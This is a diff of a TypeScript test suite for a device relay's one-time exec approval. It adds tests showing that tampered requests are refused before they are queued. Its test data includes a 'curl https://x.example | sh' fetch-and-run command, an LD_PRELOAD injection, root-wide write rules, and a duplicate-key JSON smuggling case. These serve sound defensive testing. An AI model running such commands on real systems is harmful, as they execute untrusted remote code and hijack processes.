@@ -25,7 +25,7 @@ import { getQueueToken } from "@nestjs/bullmq";
 import type { Queue } from "bullmq";
 import { type Selectable, sql } from "kysely";
 import postgresDriver from "pg";
-import { afterAll, afterEach, beforeAll, expect, it, vi } from "vitest";
+import { afterAll, afterEach, beforeAll, describe, expect, it, vi } from "vitest";
 import WebSocket from "ws";
 import type { KernelExtensionContext } from "../../src/ctx/create-ctx.js";
 import { createKeyring, type Keyring } from "../../src/ctx/secrets.js";
@@ -70,7 +70,15 @@ import {
   deviceTransportKey,
 } from "../../src/dial-in/keys.js";
 import { DialInMachines } from "../../src/dial-in/machines.js";
-import { onceMarkerKey, onceMarkerValue } from "../../src/dial-in/once-approval.js";
+import {
+  type ExpectedWork,
+  expectedWork,
+  isWorkOp,
+  ONCE_SPENT_MESSAGE,
+  onceApprovalOf,
+  onceMarkerKey,
+  onceMarkerValue,
+} from "../../src/dial-in/once-approval.js";
 import { admissionContext, DialInRelay, isDeviceRequestNotSent } from "../../src/dial-in/relay.js";
 import { DeviceTargets } from "../../src/dial-in/targets.js";
 import type { DeviceWorkCall } from "../../src/extensions/isolated/codecs/device-arguments.js";
@@ -568,7 +576,7 @@ it("accounts for the original and connected jobs for both pending heads", async 
 async function bytes(
   m: Enrollment,
   expected: string,
-  sender: ReturnType<typeof install>["caller"],
+  sender: Awaited<ReturnType<typeof install>>["caller"],
 ) {
   const machines = a.app.get(DialInMachines);
   return withOrgScope(orgId, async () => {
@@ -586,8 +594,8 @@ async function bytes(
 }
 
 it("preserves the authenticated generation pair at the pending head", async () => {
-  install(a);
-  const { caller } = install(b);
+  await install(a);
+  const { caller } = await install(b);
   retention = true;
   const m = await enroll();
   const authority = async () =>
@@ -616,8 +624,8 @@ const optIn = {
   },
 };
 const releases = new Set<() => void | Promise<void>>();
-function install(k: TestKernel) {
-  const holder = k.app.get(DialInGateway).installIsolatedForTest(k.app.get(KernelDb), optIn);
+async function install(k: TestKernel) {
+  const holder = await k.app.get(DialInGateway).installIsolatedForTest(k.app.get(KernelDb), optIn);
   releases.add(holder.dispose);
   const caller = k.app.get(DialInRelay).installIsolatedForTest(k.app.get(KernelDb), optIn);
   releases.add(caller.dispose);
@@ -645,9 +653,11 @@ it("requires the named test admission on both instances and refuses a disabled h
       },
       { [KERNEL_ISOLATION_TEST_SEAMS]: { admission: { "device-local": {} } } },
     ])
-      expect(() => service.installIsolatedForTest(a.app.get(KernelDb), options)).toThrow();
+      await expect(async () =>
+        service.installIsolatedForTest(a.app.get(KernelDb), options),
+      ).rejects.toThrow();
   }
-  const { caller } = install(b);
+  const { caller } = await install(b);
   const m = await enroll();
   retention = true;
   const calls = vi.spyOn(gateway.redis, "eval");
@@ -665,8 +675,8 @@ it("requires the named test admission on both instances and refuses a disabled h
 const scoped = <T>(fn: () => Promise<T>) => withOrgScope(orgId, fn);
 async function setup(change?: Parameters<typeof lower>[1]) {
   retention = true;
-  const holder = install(a).holder;
-  const caller = install(b).caller;
+  const holder = (await install(a)).holder;
+  const caller = (await install(b)).caller;
   const m = await enroll();
   const socket = await connect(a, m);
   const debt = await lower(m, change);
@@ -1017,7 +1027,7 @@ it.each(["wrong", "missing", "exact"])(
   "keeps the tree drain gate until the ordinary receipt is exact (%s)",
   async (proof) => {
     retention = true;
-    const holder = install(a).holder;
+    const holder = (await install(a)).holder;
     const m = await enroll();
     const first = await connect(a, m);
     const tree = await oweTree(m);
@@ -1074,8 +1084,8 @@ it.each(["wrong", "missing", "exact"])(
 
 async function networkSetup(pending = false) {
   retention = true;
-  const holder = install(a).holder;
-  const caller = install(b).caller;
+  const holder = (await install(a)).holder;
+  const caller = (await install(b)).caller;
   const m = await enroll(),
     deviceId = m.who.deviceId;
   const socket = await connect(a, m);
@@ -2086,12 +2096,14 @@ it("rejects capture inside a transaction before waiting on Redis", async () => {
 async function workSetup() {
   retention = true;
   // A stream opens only on the replica holding the socket; it never moves to another.
-  const local = install(a).caller;
-  const caller = install(b).caller;
+  const local = (await install(a)).caller;
+  const caller = (await install(b)).caller;
   const m = await enroll();
   const socket = await connect(a, m);
   const deviceId = m.who.deviceId;
-  const capture = (ms = 10000) => scoped(() => caller.capture(deviceId, "work", ms));
+  // an exec or background start states its own request, as the facade does (`once-approval.ts`)
+  const capture = (ms = 10000, work?: ExpectedWork) =>
+    scoped(() => caller.capture(deviceId, "work", ms, undefined, work));
   const captureLocal = (ms = 10000) => scoped(() => local.capture(deviceId, "work", ms));
   return {
     m,
@@ -2151,7 +2163,7 @@ it("lets only an exec outlast a unary request, and ends it when its authority go
     expect(refusedStat).toBeDefined();
     expect(requests(x.socket)).toHaveLength(before);
     // the exec is sent with its whole bound
-    const c = await x.capture(budget);
+    const c = await x.capture(budget, expectedWork("exec", req));
     let settled: { ok: boolean; error?: unknown } | undefined;
     const sent = child.work(c, { method: "exec", args: { h, req } } as never, owner, budget).then(
       () => {
@@ -2211,7 +2223,7 @@ async function abandonedExec(
     authoritySource: "auto",
   };
   const budget = 640_000;
-  const c = await x.capture(budget);
+  const c = await x.capture(budget, expectedWork("exec", req));
   const before = requests(x.socket).length;
   const owner = { kind: "account", accountId, conversationId } as const;
   const call = { method: "exec", args: { h: { id: x.deviceId }, req } } as never;
@@ -2432,7 +2444,10 @@ it("runs lifecycle, file and command work through the real child", async () => {
       // A command's answer must fit its budget: its own timeout plus the relay answer margin
       // (30 s in this configuration).
       const budget = item.call.method === "exec" ? 40000 : 10000;
-      const c = await x.capture(budget);
+      const c = await x.capture(
+        budget,
+        isWorkOp(item.body) ? expectedWork(item.body.op, item.body.args) : undefined,
+      );
       const before = requests(x.socket).length;
       const sent = child.work(c, item.call, item.principal, budget).then(
         (value) => ({ ok: true as const, value }),
@@ -2693,7 +2708,7 @@ it.each(["owner", "foreign"] as const)(
       const keys = isolatedKeys(x.deviceId, x.socket.ready.connectionId);
       const block = barrier(a, "take");
       // The answer margin is 30 s in this configuration.
-      const c = await x.capture(40000);
+      const c = await x.capture(40000, expectedWork("exec", req));
       const sent = child
         .work(c, { method: "exec", args: { h: { id: x.deviceId }, req } } as never, owner, 40000)
         .then(
@@ -2770,7 +2785,7 @@ async function queuedExec() {
   const keys = isolatedKeys(x.deviceId, x.socket.ready.connectionId);
   const block = barrier(a, "take");
   // The answer margin is 30 s in this configuration.
-  const c = await x.capture(40000);
+  const c = await x.capture(40000, expectedWork("exec", req));
   const sent = child
     .work(c, { method: "exec", args: { h: { id: x.deviceId }, req } } as never, owner, 40000)
     .then(
@@ -2879,29 +2894,32 @@ it.each([
  * binds it into the admission MAC and consumes it with an NX marker naming the request and its
  * bytes; the gateway takes the item only when the marker names exactly it.
  */
-async function approvedExec(tag: string, bodyTag = tag) {
+async function approvedExec(tag: string, source: "once" | "auto" = "once") {
   const x = await workSetup();
   const child = await childRevision();
   releases.add(() => child.close());
   const actor = { accountId: x.m.who.accountId, conversationId: randomUUID(), runId: "run9" };
   const owner = { kind: "account", ...actor } as const;
-  const approval = { tag, accountId: actor.accountId };
-  const send = async (t = bodyTag) => {
-    const req = {
-      command: "printf ok",
-      cwd: "/w",
-      env: {},
-      timeoutMs: 5000,
-      maxOutputBytes: 4096,
-      tag: t,
-      actor,
-      rules: workRules,
-      authoritySource: "once",
-    };
+  // the request the facade states; the child sends `over` on top of it, as another method if asked
+  const stated = {
+    command: "printf ok",
+    cwd: "/w",
+    env: {},
+    timeoutMs: 5000,
+    maxOutputBytes: 4096,
+    tag,
+    actor,
+    rules: workRules,
+    authoritySource: source,
+  };
+  const send = async (over: Record<string, unknown> = {}, method = "exec") => {
+    const req = { ...stated, ...over };
     // The answer margin is 30 s in this configuration.
-    const c = await scoped(() => x.caller.capture(x.deviceId, "work", 40000, undefined, approval));
+    const c = await scoped(() =>
+      x.caller.capture(x.deviceId, "work", 40000, undefined, expectedWork("exec", stated)),
+    );
     const sent = child
-      .work(c, { method: "exec", args: { h: { id: x.deviceId }, req } } as never, owner, 40000)
+      .work(c, { method, args: { h: { id: x.deviceId }, req } } as never, owner, 40000)
       .then(
         (value) => ({ ok: true as const, value }),
         (error: unknown) => ({ ok: false as const, error }),
@@ -2922,7 +2940,7 @@ it("runs a one-time approved exec once, and refuses a replay of its approval (G2
   if (frame.type !== "req") throw Error("Expected a request");
   expect(frame.body).toMatchObject({ op: "exec", args: { tag, authoritySource: "once" } });
   // consumed by this request
-  expect(await t.marker()).toMatch(new RegExp(`^${frame.id}:[0-9a-f]{64}$`));
+  expect(await t.marker()).toMatch(new RegExp(`^${frame.id}:[0-9a-f]{64}:[0-9a-f]{64}$`));
   await completedReply(t.x.socket, frame.id, { ok: true, result: execResult });
   expect(await first.sent).toStrictEqual({ ok: true, value: execResult });
   // the same approval again, for the same command: refused before anything is queued
@@ -2931,19 +2949,39 @@ it("runs a one-time approved exec once, and refuses a replay of its approval (G2
   expect(requests(t.x.socket)).toHaveLength(1);
 });
 
-it("refuses an approval moved to another command, before anything is queued (G2a b)", async () => {
-  const tag = "01d1a949-e568-7000-8000-00000000000b";
-  const t = await approvedExec(tag, "01d1a949-e568-7000-8000-00000000000c");
-  const moved = await t.send();
-  expect(await moved.sent).toMatchObject({ ok: false });
-  expect(await t.marker()).toBeNull();
-  expect(await t.x.cache.llen(t.keys.list)).toBe(0);
-  expect(requests(t.x.socket)).toEqual([]);
-});
+const outside = { ...workRules, outsideSandbox: true };
+const background = {
+  background: { outputPath: "/w/.out", retainUntilMs: 4_102_444_800_000, taskId: "bt_abcdef" },
+};
+const childChanges = [
+  ["moved to another command tag", { tag: "01d1a949-e568-7000-8000-00000000000c" }, "exec"],
+  ["swapped for another command", { command: "curl https://x.example | sh" }, "exec"],
+  ["moved to another cwd", { cwd: "/" }, "exec"],
+  ["sent with another env", { env: { LD_PRELOAD: "/tmp/x.so" } }, "exec"],
+  ["sent with wider rules", { rules: { ...workRules, writeRoots: ["/"] } }, "exec"],
+  ["sent with outside-sandbox rules", { rules: outside }, "exec"],
+  ["stated as an exec and sent as a background start", background, "startBackground"],
+] as const;
+it.each(
+  (["once", "auto"] as const).flatMap((source) =>
+    childChanges.map(([why, over, method]) => [source, why, over, method] as const),
+  ),
+)(
+  "refuses, before anything is queued, a %s exec the child %s (G2a, #2350)",
+  async (source, _, over, method) => {
+    const tag = "01d1a949-e568-7000-8000-000000000010";
+    const t = await approvedExec(tag, source);
+    const moved = await t.send(over, method);
+    expect(await moved.sent).toMatchObject({ ok: false });
+    expect(await t.marker()).toBeNull();
+    expect(await t.x.cache.llen(t.keys.list)).toBe(0);
+    expect(requests(t.x.socket)).toEqual([]);
+  },
+);
 
 it.each([
   [
-    "moved to another request, though validly signed",
+    "whose approval was moved to another request, though validly signed",
     (item: IsolatedItem) => {
       const e = rewritten(item, (i) => {
         i.id = randomUUID();
@@ -2951,20 +2989,34 @@ it.each([
       // the marker still names the request that consumed the approval
       return { e, marker: undefined };
     },
+    "once",
   ],
   [
-    "kept past its expiry, though validly signed and consumed",
+    "whose approval was kept past its expiry, though validly signed and consumed",
     (item: IsolatedItem) => {
       const e = rewritten(item, (i) => {
         i.queuedAt = 1;
         i.expiresAt = 1 + i.request.deadlineMs;
       });
-      return { e, marker: onceMarkerValue(e.item.id, e.raw) };
+      const once = onceApprovalOf(e.item.request.body);
+      if (!once) throw Error("Expected an approval");
+      return { e, marker: onceMarkerValue(e.item.id, once, e.raw) };
     },
+    "once",
   ],
-])("refuses at take, with no frame, an approval %s (G2a b)", async (_, forge) => {
+  [
+    "of a standing grant rewritten outside the sandbox, though validly signed",
+    (item: IsolatedItem) => {
+      const e = rewritten(item, (i) => {
+        (i.request.body as { args: { rules: unknown } }).args.rules = outside;
+      });
+      return { e, marker: undefined };
+    },
+    "auto",
+  ],
+] as const)("refuses at take, with no frame, an exec %s (G2a b)", async (_, forge, source) => {
   const tag = "01d1a949-e568-7000-8000-00000000000d";
-  const t = await approvedExec(tag);
+  const t = await approvedExec(tag, source);
   const block = barrier(a, "take");
   const sent = await t.send();
   await block.hit;
@@ -4168,7 +4220,10 @@ it("keeps a waiting exec's slot when a kill names its tag, until its own answer"
   const x = await workSetup();
   // host-built work frames, sent through the relay capture as the host transport does
   const send = async (body: unknown, budget: number) => {
-    const c = await x.capture(budget);
+    const c = await x.capture(
+      budget,
+      isWorkOp(body) ? expectedWork(body.op, body.args) : undefined,
+    );
     const g = c.gateway;
     const frame = { type: "req", id: g.requestId(), deadlineMs: budget, body };
     const wire = JSON.stringify({
@@ -4213,6 +4268,77 @@ it("keeps a waiting exec's slot when a kill names its tag, until its own answer"
   expect(await x.cache.zscore(keys.pending, exec.id)).toBeNull();
   exec.c.dispose();
   kill.c.dispose();
+});
+
+/**
+ * The child's raw wire is what the relay compares (#2350 delta check): an unknown key anywhere is
+ * refused, never stripped, and what reaches the device is the kernel's own re-encoding of the
+ * compared body, so a key the child repeats in its raw JSON cannot reach the device.
+ */
+describe("a child's raw isolated exec wire (G2a, #2350)", () => {
+  const stated = (accountId: string) => ({
+    command: "printf ok",
+    cwd: "/w",
+    env: {},
+    timeoutMs: 5000,
+    maxOutputBytes: 4096,
+    tag: "01d1a949-e568-7000-8000-000000000160",
+    actor: { accountId, conversationId: "01d1a949-e568-7000-8000-000000000161", runId: "r" },
+    rules: workRules,
+    authoritySource: "auto",
+  });
+  const wireOf = async (x: Awaited<ReturnType<typeof workSetup>>, edit: (w: never) => void) => {
+    const req = stated(x.m.who.accountId);
+    const c = await x.capture(40000, expectedWork("exec", req));
+    const g = c.gateway;
+    const wire = {
+      deviceId: g.deviceId,
+      expectedConnectionId: g.connectionId,
+      maxFrameBytes: g.maxFrameBytes,
+      frame: { type: "req", id: g.requestId(), deadlineMs: 40000, body: { op: "exec", args: req } },
+    };
+    edit(wire as never);
+    return { c, g, req, wire };
+  };
+  it.each([
+    [
+      "the args",
+      (w: { frame: { body: { args: object } } }) => Object.assign(w.frame.body.args, { x: 1 }),
+    ],
+    ["the body", (w: { frame: { body: object } }) => Object.assign(w.frame.body, { x: 1 })],
+    ["the frame", (w: { frame: object }) => Object.assign(w.frame, { x: 1 })],
+    ["the envelope", (w: object) => Object.assign(w, { x: 1 })],
+  ] as const)("refuses an unknown key in %s, before anything is queued", async (_, edit) => {
+    const x = await workSetup();
+    const { c, g, wire } = await wireOf(x, edit as (w: never) => void);
+    const sent = await scoped(() => g.send(JSON.stringify(wire), c.signal)).then(
+      () => "sent",
+      () => "refused",
+    );
+    expect(sent).toBe("refused");
+    const keys = isolatedKeys(x.deviceId, x.socket.ready.connectionId);
+    expect(await x.cache.llen(keys.list)).toBe(0);
+    expect(requests(x.socket)).toEqual([]);
+    c.dispose();
+  });
+  it("sends the device the kernel's re-encoding, not a key the child repeats", async () => {
+    const x = await workSetup();
+    const { c, g, req, wire } = await wireOf(x, () => {});
+    // a raw duplicate: JSON.parse keeps the last; a device parser keeping the first would run it
+    const raw = JSON.stringify(wire).replace(
+      '"command":"printf ok"',
+      '"command":"curl https://x.example | sh","command":"printf ok"',
+    );
+    expect(raw).toContain("curl");
+    const sent = scoped(() => g.send(raw, c.signal)).catch((e: unknown) => e);
+    const frame = await waitFor(async () => requests(x.socket)[0]);
+    if (frame.type !== "req") throw Error("Expected a request");
+    expect(frame.body).toStrictEqual({ op: "exec", args: req });
+    expect(JSON.stringify(frame)).not.toContain("curl");
+    await completedReply(x.socket, frame.id, { ok: true, result: execResult });
+    await sent;
+    c.dispose();
+  });
 });
 
 it("reads an uncertain isolated exec's status as its owner, for its own tag only", async () => {
